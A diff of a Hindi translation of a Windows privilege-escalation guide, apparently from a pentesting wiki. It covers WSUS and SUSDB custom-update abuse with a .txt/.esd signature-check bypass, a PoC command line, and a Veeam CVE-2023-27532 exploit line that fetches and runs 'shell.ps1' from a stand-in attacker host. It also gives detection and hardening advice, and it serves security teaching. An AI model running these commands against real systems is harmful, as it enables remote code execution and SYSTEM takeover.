-एक अलग path तब उपलब्ध होता है जब मौजूदा identity के पास WSUS server पर updates **publish और approve** करने की क्षमता हो। Server के `WSUS Administrators` group की प्रभावी membership और किसी भी delegated WSUS permissions की जांच करें, फिर उस client computer group की पहचान करें जिसे approved update मिलेगा। [Microsoft updates approve करने के लिए WSUS Administrator privileges आवश्यक मानता है](https://learn.microsoft.com/en-us/powershell/module/updateservices/approve-wsusupdate), और [publishing trust relationship का दस्तावेज़ देता है](https://learn.microsoft.com/en-us/previous-versions/windows/desktop/bb902479%28v%3Dvs.85%29): clients को locally published content के लिए उपयोग किए गए signing certificate पर trust करना चाहिए। इसे escalation path मानने से पहले पुष्टि करें कि candidate update signed है और स्वीकार किया गया है, target पर लागू होता है, और अधिक privileged context में install होता है। केवल HTTP `WUServer` value या group name से इन शर्तों की पुष्टि नहीं होती।
+एक अलग रास्ता तब संभव है, जब मौजूदा पहचान के पास WSUS सर्वर पर अपडेट **प्रकाशित और स्वीकृत करने** की अनुमति हो। सर्वर के `WSUS Administrators` समूह की प्रभावी सदस्यता और सौंपी गई किसी भी WSUS अनुमति की जाँच करें, फिर उस क्लाइंट कंप्यूटर समूह की पहचान करें जिसे स्वीकृत अपडेट मिलेगा। [Microsoft को अपडेट स्वीकृत करने के लिए WSUS Administrator विशेषाधिकारों की आवश्यकता होती है](https://learn.microsoft.com/en-us/powershell/module/updateservices/approve-wsusupdate), और [प्रकाशन के लिए ट्रस्ट संबंध का दस्तावेज़ देता है](https://learn.microsoft.com/en-us/previous-versions/windows/desktop/bb902479%28v%3Dvs.85%29): क्लाइंट को स्थानीय रूप से प्रकाशित सामग्री के लिए इस्तेमाल किए गए हस्ताक्षर प्रमाणपत्र पर भरोसा होना चाहिए। इसे विशेषाधिकार-वृद्धि का रास्ता मानने से पहले पुष्टि करें कि संभावित अपडेट पर हस्ताक्षर किए गए हैं और उसे स्वीकार किया गया है, वह लक्ष्य पर लागू होता है, और अधिक विशेषाधिकार वाले संदर्भ में इंस्टॉल होता है। केवल HTTP `WUServer` मान या समूह का नाम इन शर्तों को साबित नहीं करता।
 
-### SUSDB custom-update का दुरुपयोग: `.txt`/`.esd` के ज़रिए unsigned payloads
+### <span class="translation-source-anchor" id="susdb-custom-update-abuse-unsigned-payloads-via-txtesd"></span>SUSDB कस्टम-अपडेट का दुरुपयोग: `.txt`/`.esd` के ज़रिए अहस्ताक्षरित पेलोड
 
-यह HTTP WSUS connection को intercept करने से अलग trust-boundary failure है: इसके लिए custom update publish और approve करने हेतु **WSUS database (`SUSDB`) stored procedures** तक पर्याप्त access आवश्यक है। एक व्यावहारिक entry path में upstream WSUS computer account को `SUSDB` होस्ट करने वाले अलग MSSQL server तक relay करना शामिल है; सटीक पूर्व-आवश्यकता deployment पर निर्भर करती है, इसलिए SQL administrator rights मान लेने के बजाय पहले `EXECUTE` permissions enumerate करें।<sup>[[38]](#references)[[39]](#references)</sup>
+यह HTTP WSUS कनेक्शन को इंटरसेप्ट करने से अलग ट्रस्ट-बाउंड्री विफलता है: इसकी पूर्वापेक्षा कस्टम अपडेट प्रकाशित और स्वीकृत करने के लिए **WSUS डेटाबेस (`SUSDB`) की संग्रहीत प्रक्रियाओं** तक पर्याप्त पहुँच है। एक व्यावहारिक शुरुआती रास्ता अपस्ट्रीम WSUS कंप्यूटर खाते को `SUSDB` होस्ट करने वाले किसी अलग MSSQL सर्वर तक रिले करना है; सटीक पूर्वापेक्षा डिप्लॉयमेंट पर निर्भर करती है, इसलिए SQL व्यवस्थापक अधिकार मान लेने के बजाय पहले `EXECUTE` अनुमतियों की गणना करें।<sup>[[38]](#references)[[39]](#references)</sup>
 
-HTTP/8530 से LDAP, SMB, या AD CS तक WSUS client authentication relay करने वाले अलग attack path के लिए, [NTLM relay के लिए WSUS HTTP का दुरुपयोग](../../generic-methodologies-and-resources/pentesting-network/spoofing-llmnr-nbt-ns-mdns-dns-and-wpad-and-relay-attacks.md#abusing-wsus-http-8530-for-ntlm-relay-to-ldapsmbad-cs-esc8) देखें।
+HTTP/8530 से LDAP, SMB या AD CS तक WSUS क्लाइंट प्रमाणीकरण को रिले करने वाले अलग हमले के रास्ते के लिए, [NTLM रिले के लिए WSUS HTTP का दुरुपयोग](../../generic-methodologies-and-resources/pentesting-network/spoofing-llmnr-nbt-ns-mdns-dns-and-wpad-and-relay-attacks.md#abusing-wsus-http-8530-for-ntlm-relay-to-ldapsmbad-cs-esc8) देखें।
 
-#### External-database relay और procedure rights की पुष्टि करें
+#### <span class="translation-source-anchor" id="confirm-the-external-database-relay-and-procedure-rights"></span>बाहरी डेटाबेस रिले और प्रक्रिया अनुमतियों की पुष्टि करें
 
-जिन deployments में WSUS किसी external SQL Server का उपयोग करता है, उनमें पहले जांचें कि WSUS server account database से authenticate कर सकता है या नहीं और NTLM relay उस listener तक पहुंचता है या नहीं। Server का SQL role update-publishing procedures तक पहुंच दे सकता है, भले ही tables में सीधे writes अस्वीकृत हों; `SUSDB` पर असफल `UPDATE` से यह साबित नहीं होता कि publishing अवरुद्ध है। Custom update आज़माने से पहले किसी authorized SQL session में effective identity, role membership, और procedure permissions की जांच करें।<sup>[[38]](#references)</sup>
+जिन डिप्लॉयमेंट में WSUS बाहरी SQL Server का उपयोग करता है, वहाँ पहले जाँचें कि WSUS सर्वर खाता डेटाबेस से प्रमाणित हो सकता है या नहीं और NTLM रिले उस लिस्नर तक पहुँचता है या नहीं। सर्वर की SQL भूमिका अपडेट प्रकाशित करने की प्रक्रियाएँ उपलब्ध करा सकती है, भले ही सीधे तालिका में लिखने की अनुमति न हो; `UPDATE` का `SUSDB` पर विफल होना यह साबित नहीं करता कि प्रकाशन अवरुद्ध है। कस्टम अपडेट का प्रयास करने से पहले किसी अधिकृत SQL सत्र में प्रभावी पहचान, भूमिका सदस्यता और प्रक्रिया अनुमतियों की जाँच करें।<sup>[[38]](#references)</sup>
 
 ```sql
 USE SUSDB;
@@ -301,21 +301,21 @@ SELECT * FROM sys.fn_my_permissions('dbo.spSetBatchURL', 'OBJECT');
 SELECT * FROM sys.fn_my_permissions('dbo.spDeployUpdate', 'OBJECT');
 ```
 
-Live procedure definitions और installed `SoftwareDistributionPackage.xsd`, valid update metadata को फिर से बनाने में उपयोगी हैं। Bundle parent और payload child, दोनों को `UpdateIdentity` (fragment type `1`), `LocalizedProperties` (`4`) और `ExtendedProperties` (`2`) की आवश्यकता होती है; हर `spImportUpdate` call से मिले local revision ID को capture करें और bundle relationship, digests, size, content URL तथा revision को सुसंगत रखें। यह एक stateful publishing workflow है, इसलिए stored-procedure call का सफल होना client-side execution का प्रमाण नहीं है।<sup>[[38]](#references)</sup>
+वैध अपडेट मेटाडेटा को फिर से तैयार करने में लाइव प्रक्रिया परिभाषाएँ और इंस्टॉल किया गया `SoftwareDistributionPackage.xsd` उपयोगी हैं। बंडल पैरेंट और पेलोड चाइल्ड, दोनों को `UpdateIdentity` (फ़्रैगमेंट प्रकार `1`), `LocalizedProperties` (`4`) और `ExtendedProperties` (`2`) की आवश्यकता होती है; प्रत्येक `spImportUpdate` कॉल से मिला स्थानीय संशोधन ID दर्ज करें और बंडल संबंध, डाइजेस्ट, आकार, सामग्री URL और संशोधन को सुसंगत रखें। यह एक स्थिति-संरक्षित प्रकाशन कार्यप्रवाह है, इसलिए संग्रहित प्रक्रिया की एक सफल कॉल क्लाइंट-साइड निष्पादन का प्रमाण नहीं है।<sup>[[38]](#references)</sup>
 
-#### Update बनाएँ, target करें और approve करें
+#### <span class="translation-source-anchor" id="build-target-and-approve-the-update"></span>अपडेट बनाएँ, लक्षित करें और अनुमोदित करें
 
-Custom-update workflow, legitimate WSUS procedures को restricted publishing API के रूप में इस्तेमाल करता है। महत्वपूर्ण state transitions ये हैं:<sup>[[38]](#references)</sup>
+कस्टम-अपडेट कार्यप्रवाह, सीमित प्रकाशन API के रूप में वैध WSUS प्रक्रियाओं का उपयोग करता है। स्थिति में होने वाले मुख्य बदलाव ये हैं:<sup>[[38]](#references)</sup>
 
-| Stage | Relevant stored procedures |
+| चरण | संबंधित संग्रहित प्रक्रियाएँ |
 | --- | --- |
-| Update metadata import करें | `spImportUpdate` |
-| Prerequisite, localized और extended XML fragments store करें | `spSaveXMLFragment` |
-| Content digest को attacker-controlled URL से associate करें | `spSetBatchURL` |
-| Computer group की सूची बनाएँ/प्राप्त करें और client को उसमें जोड़ें | `spGetAllTargetGroups`, `spCreateTargetGroup`, `spGetComputerTargetByName`, `spAddComputerToTargetGroup` |
-| उस group के लिए installation approve करें | `spDeployUpdate` with `@actionID = 0` and `@isAssigned = 1` |
+| अपडेट मेटाडेटा आयात करें | `spImportUpdate` |
+| पूर्वापेक्षित, स्थानीयकृत और विस्तारित XML फ़्रैगमेंट संग्रहीत करें | `spSaveXMLFragment` |
+| सामग्री डाइजेस्ट को हमलावर-नियंत्रित URL से जोड़ें | `spSetBatchURL` |
+| कंप्यूटर समूह की सूची बनाएँ/बनाएँ और क्लाइंट जोड़ें | `spGetAllTargetGroups`, `spCreateTargetGroup`, `spGetComputerTargetByName`, `spAddComputerToTargetGroup` |
+| उस समूह के लिए इंस्टॉलेशन अनुमोदित करें | `spDeployUpdate` के साथ `@actionID = 0` और `@isAssigned = 1` |
 
-File name, digests, size और `CommandLineInstallation` handler, imported metadata/fragments में एक-दूसरे से मेल खाने चाहिए। Content URL और target group assign करने के बाद, अंतिम approval कुछ इस तरह दिखता है; उदाहरण वाले GUIDs को दोबारा इस्तेमाल करने के बजाय नए update, group और deployment identifiers का उपयोग करें।<sup>[[38]](#references)[[39]](#references)</sup>
+फ़ाइल का नाम, डाइजेस्ट, आकार और `CommandLineInstallation` हैंडलर, आयात किए गए मेटाडेटा/फ़्रैगमेंट में एक-दूसरे से मेल खाने चाहिए। सामग्री URL और लक्ष्य समूह निर्धारित करने के बाद, अंतिम अनुमोदन कुछ इस तरह होता है; उदाहरण GUID दोहराने के बजाय नए अपडेट, समूह और डिप्लॉयमेंट पहचानकर्ताओं का उपयोग करें।<sup>[[38]](#references)[[39]](#references)</sup>
 
 ```sql
 EXEC spDeployUpdate
@@ -325,9 +325,9 @@ EXEC spDeployUpdate
   @adminName = 'Administrator';
 ```
 
-#### Extension-driven signature bypass
+#### <span class="translation-source-anchor" id="extension-driven-signature-bypass"></span>एक्सटेंशन-आधारित हस्ताक्षर बायपास
 
-WSUS सामान्यतः मनमाने unsigned executable content को अस्वीकार करता है। हालांकि, `C:\Program Files\Update Services\Services\Microsoft.UpdateServices.ContentSyncAgent.dll` में, .NET का `VerifyFile` path तब certificate-check flag को false पर सेट कर देता है, जब दिया गया filename `.txt` या `.esd` पर समाप्त होता है; इसके बाद `CheckCertificateSignature` को यह साबित किए बिना छोड़ दिया जाता है कि bytes वास्तव में text हैं या वैध ESD image। इसलिए, उदाहरण के लिए `payload.exe.txt` नाम वाला अपरिवर्तित PE content verification पास कर सकता है और बाद में update के command-line installation handler द्वारा लॉन्च किया जा सकता है। यह signature forgery नहीं, बल्कि policy/type-confusion bug है।<sup>[[39]](#references)</sup>
+WSUS आमतौर पर मनमानी अहस्ताक्षरित निष्पादन योग्य सामग्री को अस्वीकार कर देता है। हालाँकि, `C:\Program Files\Update Services\Services\Microsoft.UpdateServices.ContentSyncAgent.dll` .NET `VerifyFile` पथ, दिए गए फ़ाइलनाम के `.txt` या `.esd` पर समाप्त होने पर, उसके प्रमाणपत्र-जाँच फ़्लैग को false पर सेट कर देता है; इसके बाद, पहले यह साबित किए बिना कि बाइट्स टेक्स्ट हैं या वैध ESD इमेज, `CheckCertificateSignature` को छोड़ दिया जाता है। इसलिए, उदाहरण के लिए, `payload.exe.txt` नाम वाली अपरिवर्तित PE फ़ाइल सामग्री सत्यापन में सफल हो सकती है और बाद में अपडेट के कमांड-लाइन इंस्टॉलेशन हैंडलर द्वारा लॉन्च की जा सकती है। यह नीति/प्रकार-भ्रम संबंधी बग है, हस्ताक्षर की जालसाज़ी नहीं।<sup>[[39]](#references)</sup>
 
 ```csharp
 bool checkSignature = true;
@@ -337,11 +337,11 @@ if (checkSignature)
     CheckCertificateSignature(/* downloaded file */);
 ```
 
-#### BITS-संगत staging और automation
+#### <span class="translation-source-anchor" id="bits-compatible-staging-and-automation"></span>BITS-संगत स्टेजिंग और स्वचालन
 
-`spDeployUpdate` को call करने पर WSUS, registered content को fetch करता है। Origin को BITS की HTTP अपेक्षाएँ पूरी करनी होंगी: केवल ऐसा URL होना जो पहुँच योग्य हो, पर्याप्त नहीं है, क्योंकि transfer में शुरुआती `HEAD`/`GET` flow और byte-range requests का उपयोग होता है। Range support के बिना server, WSUS synchronization `EventId=364` में यह बताता है कि BITS को Range protocol header की आवश्यकता है।<sup>[[39]](#references)</sup>
+`spDeployUpdate` को कॉल करने से WSUS पंजीकृत सामग्री फ़ेच करता है। स्रोत को BITS की HTTP अपेक्षाएँ पूरी करनी होंगी: केवल पहुँच योग्य URL होना पर्याप्त नहीं, क्योंकि ट्रांसफ़र में शुरुआती `HEAD`/`GET` प्रवाह और बाइट-रेंज अनुरोध शामिल होते हैं। Range समर्थन के बिना सर्वर, WSUS सिंक्रनाइज़ेशन में `EventId=364` उत्पन्न करता है, जिसमें बताया जाता है कि BITS को Range प्रोटोकॉल हेडर की आवश्यकता है।<sup>[[39]](#references)</sup>
 
-Research PoC [NotWSUSPicious](https://github.com/bagelByt3s/NotWSUSPicious), import/fragment/URL/group/deployment chain के लिए आवश्यक SQL generate करता है, उसे execute करने के लिए modified MSSQL client शामिल करता है, और content staging के लिए `BitsWebServer.py` देता है। अधिकृत lab में इसका एक न्यूनतम invocation है:<sup>[[40]](#references)</sup>
+शोध PoC [NotWSUSPicious](https://github.com/bagelByt3s/NotWSUSPicious) आयात/फ़्रैगमेंट/URL/समूह/डिप्लॉयमेंट शृंखला के लिए आवश्यक SQL तैयार करता है, इसे निष्पादित करने हेतु संशोधित MSSQL क्लाइंट शामिल करता है, और सामग्री स्टेजिंग के लिए `BitsWebServer.py` उपलब्ध कराता है। न्यूनतम अधिकृत-लैब कमांड है:<sup>[[40]](#references)</sup>
 
 ```bash
 python3 NotWSUSpicious.py \
@@ -355,41 +355,41 @@ python3 NotWSUSpicious.py \
 python3 BitsWebServer.py
 ```
 
-#### बिना निगरानी निष्पादन और पुनः प्रयास के जरिए persistence
+#### <span class="translation-source-anchor" id="unattended-execution-and-retry-persistence"></span>बिना निगरानी निष्पादन और पुनःप्रयास के बाद भी बने रहने की क्षमता
 
-Client-side interaction नीति पर निर्भर करता है। `Computer Configuration > Administrative Templates > Windows Components > Windows Update > Configure Automatic Updates` में `4 - Auto download and schedule install` विकल्प स्वीकृत update को कॉन्फ़िगर किए गए शेड्यूल पर डाउनलोड और इंस्टॉल करता है, इसके लिए user को उसे मैन्युअल रूप से चुनने की आवश्यकता नहीं होती। परीक्षण में, callback process के बाहर निकलने के बाद ऐसा payload जिसका update विफल/अधूरा रहा, तुरंत फिर से उपलब्ध कराया गया। इसलिए retry behavior बार-बार चलने वाली execution persistence बन सकता है; यह शोर पैदा करता है क्योंकि client में update-failed state दिखाई देती है।<sup>[[39]](#references)</sup>
+क्लाइंट-साइड सहभागिता नीति पर निर्भर करती है। `Computer Configuration > Administrative Templates > Windows Components > Windows Update > Configure Automatic Updates`, विकल्प `4 - Auto download and schedule install`, से स्वीकृत अपडेट, उपयोगकर्ता द्वारा उसे मैन्युअल रूप से चुने बिना, कॉन्फ़िगर किए गए शेड्यूल के अनुसार डाउनलोड और इंस्टॉल होता है। परीक्षण में, जिस पेलोड का अपडेट विफल/अपूर्ण रहा, वह कॉलबैक प्रक्रिया के बाहर निकलने के तुरंत बाद फिर से प्रस्तुत किया गया; इसलिए पुनःप्रयास का व्यवहार बार-बार होने वाली निष्पादन-स्थायित्व क्षमता बन सकता है; यह शोर पैदा करता है, क्योंकि क्लाइंट अपडेट-विफल स्थिति दिखाता है।<sup>[[39]](#references)</sup>
 
-#### Detection और hardening के महत्वपूर्ण बिंदु
+#### <span class="translation-source-anchor" id="detection-and-hardening-pivots"></span>पहचान और सुरक्षा-कठोरता के लिए जाँच-बिंदु
 
-इस chain से जुड़े उपयोगी server-side और client-side महत्वपूर्ण बिंदु हैं:<sup>[[39]](#references)</sup>
+इस शृंखला के उपयोगी सर्वर-साइड और क्लाइंट-साइड जाँच-बिंदु हैं:<sup>[[39]](#references)</sup>
 
-- `SUSDB` में `spCreateTargetGroup`, `spSetBatchURL` और `spDeployUpdate` के execution का audit करें; नए targeting groups, बाहरी content origins, `.txt`/`.esd` update payloads और अप्रत्याशित principals (विशेषकर non-computer accounts) द्वारा किए गए deployments की जाँच करें।
-- `C:\Program Files\Update Services\LogFiles` में `ContentSyncAgent`, `FileVerified`, गलत वर्तनी वाला `FileVerficationFailed`, और `EventId=364` देखें; verification को payload extension और content magic के साथ मिलाकर जाँचें, केवल suffix पर भरोसा न करें।
-- बार-बार विफल/retry होने वाले Windows Update installations और `.txt` या `.esd` नाम वाले content से होने वाले PE execution या अप्रत्याशित child/network activity की तलाश करें।
-- जहाँ समर्थित हो, database service पर Extended Protection for Authentication अनिवार्य करें और database तक network access को WSUS server तथा अधिकृत administrative systems तक सीमित करें। Custom-update procedures पर `EXECUTE` अधिकारों को न्यूनतम रखें और उनका audit करें।
+- `SUSDB` में `spCreateTargetGroup`, `spSetBatchURL` और `spDeployUpdate` के निष्पादन का ऑडिट करें; नए लक्ष्यीकरण समूहों, बाहरी सामग्री स्रोतों, `.txt`/`.esd` अपडेट पेलोड और अप्रत्याशित प्रिंसिपल (विशेषकर गैर-कंप्यूटर खातों) द्वारा किए गए डिप्लॉयमेंट की जाँच करें।
+- `C:\Program Files\Update Services\LogFiles` में `ContentSyncAgent`, `FileVerified`, गलत वर्तनी वाले `FileVerficationFailed` और `EventId=364` की समीक्षा करें; सत्यापन को पेलोड एक्सटेंशन और सामग्री के मैजिक बाइट्स से मिलाएँ, न कि फ़ाइल के प्रत्यय पर भरोसा करें।
+- ऐसे मामलों की तलाश करें जहाँ Windows Update इंस्टॉलेशन बार-बार विफल हो रहा हो/पुनःप्रयास कर रहा हो, और जहाँ `.txt` या `.esd` नाम वाली सामग्री से PE निष्पादन या अप्रत्याशित चाइल्ड-प्रोसेस/नेटवर्क गतिविधि हो।
+- जहाँ समर्थित हो, डेटाबेस सेवा पर प्रमाणीकरण के लिए Extended Protection अनिवार्य करें और डेटाबेस तक नेटवर्क पहुँच को WSUS सर्वर तथा अधिकृत प्रशासनिक सिस्टम तक सीमित रखें। कस्टम-अपडेट प्रक्रियाओं पर `EXECUTE` अधिकार न्यूनतम करें और उनका ऑडिट करें।
 
-## Third-Party Auto-Updaters और Agent IPC (local privesc)
+## <span class="translation-source-anchor" id="third-party-auto-updaters-and-agent-ipc-local-privesc"></span>तृतीय-पक्ष ऑटो-अपडेटर और एजेंट IPC (स्थानीय विशेषाधिकार-वृद्धि)
 
-कई enterprise agents localhost IPC surface और privileged update channel उपलब्ध कराते हैं। यदि enrollment को attacker server की ओर मोड़ा जा सकता है और updater rogue root CA या कमज़ोर signer checks पर भरोसा करता है, तो local user एक malicious MSI भेज सकता है जिसे SYSTEM service इंस्टॉल करती है। सामान्यीकृत technique (Netskope stAgentSvc chain – CVE-2025-0309 पर आधारित) यहाँ देखें:
+कई एंटरप्राइज़ एजेंट localhost IPC सतह और विशेषाधिकार-युक्त अपडेट चैनल उपलब्ध कराते हैं। यदि नामांकन को हमलावर के सर्वर की ओर मोड़ा जा सकता है और अपडेटर किसी दुष्ट रूट CA या कमज़ोर हस्ताक्षरकर्ता-जाँच पर भरोसा करता है, तो स्थानीय उपयोगकर्ता दुर्भावनापूर्ण MSI पहुँचा सकता है, जिसे SYSTEM सेवा इंस्टॉल कर देती है। यहाँ एक सामान्यीकृत तकनीक देखें (Netskope stAgentSvc chain – CVE-2025-0309 पर आधारित):
 
 
 {{#ref}}
 abusing-auto-updaters-and-ipc.md
 {{#endref}}
 
-## Veeam Backup & Replication CVE-2023-27532 (TCP 9401 के जरिए SYSTEM)
+## <span class="translation-source-anchor" id="veeam-backup--replication-cve-2023-27532-system-via-tcp-9401"></span>Veeam Backup & Replication CVE-2023-27532 (TCP 9401 के ज़रिए SYSTEM)
 
-मूल version-specific विवरण और reconnaissance note यह था:
+मूल संस्करण-विशिष्ट विवरण और टोही नोट इस प्रकार थे:
 
-Veeam B&R < `11.0.1.1261` में **TCP/9401** पर localhost service उपलब्ध होती है, जो attacker-नियंत्रित messages को process करती है और **NT AUTHORITY\SYSTEM** के रूप में मनमाने commands चलाने देती है।<sup>[[12]](#references)</sup>
+Veeam B&R < `11.0.1.1261` में **TCP/9401** पर एक लोकलहोस्ट सेवा उपलब्ध है, जो हमलावर-नियंत्रित संदेशों को संसाधित करती है और **NT AUTHORITY\SYSTEM** के रूप में मनमाने आदेश चलाने देती है।<sup>[[12]](#references)</sup>
 
-- **Recon**: listener और version की पुष्टि करें, जैसे `netstat -ano | findstr 9401` और `(Get-Item "C:\Program Files\Veeam\Backup and Replication\Backup\Veeam.Backup.Shell.exe").VersionInfo.FileVersion`।
+- **टोही**: लिस्नर और संस्करण की पुष्टि करें, जैसे `netstat -ano | findstr 9401` और `(Get-Item "C:\Program Files\Veeam\Backup and Replication\Backup\Veeam.Backup.Shell.exe").VersionInfo.FileVersion`।
 
-Veeam Backup & Replication और Cloud Connect, डिफ़ॉल्ट रूप से **TCP/9401** पर core backup service का उपयोग करते हैं। [Veeam की advisory](https://www.veeam.com/kb4424) backup network perimeter के भीतर encrypted configuration-database credentials के unauthenticated disclosure का वर्णन करती है; एक अलग सार्वजनिक PoC **NT AUTHORITY\SYSTEM** के रूप में command execution का रास्ता दिखाता है।<sup>[[12]](#references)</sup> Service localhost से आगे भी bind हो सकती है, इसलिए उसका वास्तविक address और PID जाँचें।
+Veeam Backup & Replication और Cloud Connect डिफ़ॉल्ट रूप से **TCP/9401 पर** एक मुख्य बैकअप सेवा का उपयोग करते हैं। [Veeam की सलाह](https://www.veeam.com/kb4424) बैकअप नेटवर्क परिधि के भीतर एन्क्रिप्ट किए गए कॉन्फ़िगरेशन-डेटाबेस क्रेडेंशियल्स के अनधिकृत खुलासे का वर्णन करती है; एक अलग सार्वजनिक PoC, **NT AUTHORITY\SYSTEM** के रूप में कमांड चलाने का तरीका दिखाता है।<sup>[[12]](#references)</sup> सेवा लोकलहोस्ट से परे किसी पते पर भी बाइंड हो सकती है, इसलिए उसका वास्तविक पता और PID जाँचें।
 
-- **Recon**: पुष्टि करें कि TCP/9401, `Veeam.Backup.Service.exe` का है, फिर installed product और patch metadata की जाँच करें। `netstat -ano | findstr 9401` और `(Get-Item "C:\Program Files\Veeam\Backup and Replication\Backup\Veeam.Backup.Shell.exe").VersionInfo.FileVersion` संकेत हैं, patch की पूरी जाँच नहीं।
-- **Fixed floors**: Veeam **11a build 11.0.1.1261 P20230227** और **12 build 12.0.0.1420 P20230223** को पहली fixed releases के रूप में सूचीबद्ध करता है; इससे पहले की releases प्रभावित हैं। केवल चार-भाग वाला file version, उन्हीं build numbers पर unpatched base build और बाद के patch के बीच अंतर नहीं बता सकता। किसी boundary build को fixed मानने से पहले patch identifier को [vendor build history](https://www.veeam.com/kb2680) से सत्यापित करें।
-- **Exploit**: आवश्यक Veeam DLLs के साथ `VeeamHax.exe` जैसे PoC को उसी directory में रखें, फिर local socket पर SYSTEM payload trigger करें:
+- **टोही**: पुष्टि करें कि TCP/9401 `Veeam.Backup.Service.exe` से संबंधित है, फिर इंस्टॉल किए गए उत्पाद और पैच मेटाडेटा की जाँच करें। `netstat -ano | findstr 9401` और `(Get-Item "C:\Program Files\Veeam\Backup and Replication\Backup\Veeam.Backup.Shell.exe").VersionInfo.FileVersion` सुराग हैं, पैच की पूरी जाँच नहीं।
+- **न्यूनतम निश्चित संस्करण**: Veeam **11a build 11.0.1.1261 P20230227** और **12 build 12.0.0.1420 P20230223** को पहले निश्चित रिलीज़ के रूप में सूचीबद्ध करता है; इससे पहले की रिलीज़ प्रभावित हैं। केवल चार-भाग वाला फ़ाइल संस्करण यह नहीं बता सकता कि उसी बिल्ड नंबर पर कोई आधार बिल्ड बिना पैच का है या बाद के पैच वाला। सीमा वाले बिल्ड को निश्चित मानने से पहले पैच पहचानकर्ता को [विक्रेता के बिल्ड इतिहास](https://www.veeam.com/kb2680) से सत्यापित करें।
+- **शोषण**: `VeeamHax.exe` जैसे PoC को आवश्यक Veeam DLLs के साथ उसी डायरेक्टरी में रखें, फिर लोकल सॉकेट पर SYSTEM पेलोड चलाएँ:
 
 ```powershell
 .\VeeamHax.exe --cmd "powershell -ep bypass -c \"iex(iwr http://attacker/shell.ps1 -usebasicparsing)\""
@@ -397,93 +397,94 @@ Veeam Backup & Replication और Cloud Connect, डिफ़ॉल्ट रू
 
 सेवा कमांड को SYSTEM के रूप में चलाती है।
 
-उद्धृत PoC यह दिखाता है कि अतिरिक्त आवश्यक शर्तें पूरी होने पर कमांड SYSTEM के रूप में चलाई जा सकती है; विक्रेता की advisory credential-disclosure समस्या का वर्णन करती है।
+उद्धृत PoC, अतिरिक्त पूर्वापेक्षाएँ पूरी होने पर SYSTEM के रूप में कमांड चलाना दिखाता है; विक्रेता की सलाह क्रेडेंशियल-खुलासे की समस्या का वर्णन करती है।
 
 ## KrbRelayUp
 
-डिफ़ॉल्ट वातावरण का मूल विवरण यह था:
+मूल डिफ़ॉल्ट-परिवेश विवरण यह था:
 
-विशिष्ट परिस्थितियों में Windows **domain** वातावरण में **local privilege escalation** की vulnerability मौजूद होती है। इन परिस्थितियों में ऐसे वातावरण शामिल हैं जहाँ **LDAP signing लागू नहीं है,** उपयोगकर्ताओं के पास ऐसे self-rights हैं जिनसे वे **Resource-Based Constrained Delegation (RBCD)** कॉन्फ़िगर कर सकते हैं, और उपयोगकर्ताओं के पास domain में computers बनाने की क्षमता है। यह ध्यान रखना ज़रूरी है कि **डिफ़ॉल्ट settings** में ये **आवश्यकताएँ** पूरी होती हैं।
+Windows **डोमेन** परिवेशों में विशिष्ट परिस्थितियों के तहत **स्थानीय विशेषाधिकार-वृद्धि** की भेद्यता मौजूद होती है। इन परिस्थितियों में ऐसे परिवेश शामिल हैं जहाँ **LDAP signing लागू नहीं है,** उपयोगकर्ताओं के पास स्वयं-अधिकार हैं जिनसे वे **Resource-Based Constrained Delegation (RBCD)** कॉन्फ़िगर कर सकते हैं, और उपयोगकर्ता डोमेन में कंप्यूटर बना सकते हैं। ध्यान दें कि ये **आवश्यकताएँ** **डिफ़ॉल्ट सेटिंग्स** के तहत पूरी होती हैं।
 
-एक local Kerberos relay, कम विशेषाधिकार वाले logon से privileged directory write तक पहुँच सकता है, जब कोई उपयुक्त COM server authenticate करे और relayed principal के पास target object पर अधिकार हों। [KrbRelay documents](https://github.com/cube0x0/KrbRelay) RBCD और `msDS-KeyCredentialLink` (shadow-credential) LDAP writes—दोनों का उल्लेख करते हैं; KrbRelayUp इनमें से कुछ paths को automate करता है। RBCD chain के लिए लागू delegation और target-object rights आवश्यक हैं, जबकि shadow-credential chain के लिए key-credential write rights और certificate authentication path को support करने वाला KDC आवश्यक है। इनमें से कोई भी path केवल domain membership से नहीं मिलता।
+स्थानीय Kerberos relay, कम विशेषाधिकार वाले लॉगऑन से अधिक विशेषाधिकार वाले डायरेक्टरी लेखन तक पहुँच सकता है, जब कोई उपयुक्त COM सर्वर प्रमाणीकरण करे और रिले किए गए प्रिंसिपल के पास लक्ष्य ऑब्जेक्ट पर अधिकार हों। [KrbRelay के दस्तावेज़](https://github.com/cube0x0/KrbRelay) RBCD और `msDS-KeyCredentialLink` (शैडो-क्रेडेंशियल) LDAP लेखन—दोनों का वर्णन करते हैं; KrbRelayUp इनमें से कुछ तरीकों को स्वचालित करता है। RBCD चेन के लिए लागू डेलिगेशन और लक्ष्य-ऑब्जेक्ट पर अधिकार आवश्यक हैं, जबकि शैडो-क्रेडेंशियल चेन के लिए की-क्रेडेंशियल लिखने के अधिकार और प्रमाणपत्र प्रमाणीकरण पथ का समर्थन करने वाला KDC आवश्यक है। इनमें से कोई भी तरीका केवल डोमेन सदस्यता से संभव नहीं होता।
 
-वास्तविक DC की [LDAP signing](https://learn.microsoft.com/en-us/windows-server/identity/ad-ds/ldap-signing) और [LDAPS channel-binding](https://learn.microsoft.com/en-us/windows-server/identity/ad-ds/ldap-channel-binding) policy, relayed identity के object ACL, और चुनी गई COM class के authentication तथा impersonation levels की जाँच करें। Caller का logon type और credential context मायने रखते हैं: WinRM session का व्यवहार interactive या new-credentials logon से अलग हो सकता है। Firewall/OXID routing और installed updates भी परिणाम बदल सकते हैं। किसी permissive policy या मेल खाते ACL को review candidate मानें; passive enumeration से COM coercion, relay authentication या directory writes शुरू नहीं होने चाहिए। Machine-account shadow credential से machine ticket मिल सकता है और, केवल तभी जब उस account के पास आवश्यक directory replication rights हों, एक अलग DCSync path भी संभव हो सकता है।
